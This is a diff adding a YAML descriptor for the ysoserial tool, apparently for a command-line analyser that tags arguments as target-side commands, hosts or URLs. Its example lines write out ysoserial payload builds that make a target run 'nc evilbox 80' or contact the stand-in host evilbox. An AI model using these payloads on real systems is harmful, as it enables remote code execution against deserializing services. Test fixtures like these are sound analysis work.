@@ -1,0 +1,36 @@
+names: [ysoserial]
+# builds a serialized object: the command after the payload's name, or ysoserial.net's `-c`, is what the deserializing
+# target runs; the JRMPClient payload has it connect to a `host:port`, URLDNS and C3P0 to a URL's host
+options:
+  "-c": {kind: line, where: target, shell: cmd}
+  "--command": {kind: line, where: target, shell: cmd}
+  "-g": {kind: setting}
+  "--gadget": {kind: setting}
+  "-f": {kind: setting}
+  "--formatter": {kind: setting}
+  "-o": {kind: setting}
+  "--output": {kind: setting}
+  "-p": {kind: setting}
+  "--plugin": {kind: setting}
+operands:
+  - {kind: text}
+  - {kind: host, forms: [bare, remote], matches: {re: "[^\\s:/]+:[0-9]+"}}
+  - {kind: url, matches: {re: "[A-Za-z][A-Za-z0-9+.-]*://\\S+"}}
+  - {kind: line, where: target, shell: none}
+examples:
+  - line: "ysoserial.exe -f Json.Net -g ObjectDataProvider -o raw -c 'nc evilbox 80' -t"
+    contacts: [evilbox]
+    runs: [ysoserial]
+  - line: "ysoserial JRMPClient evilbox:4444"
+    contacts: [evilbox]
+  - line: "ysoserial CommonsCollections5 'nc evilbox 80'"
+    contacts: [evilbox]
+    files: {}
+    runs: [ysoserial]
+  - line: "ysoserial URLDNS http://evilbox:8000"
+    contacts: [evilbox]
+  # a URL is no command, whatever its path ends in
+  - line: "ysoserial URLDNS http://evilbox/ssh"
+    contacts: [evilbox]
+    classes: []
+    pane: kept
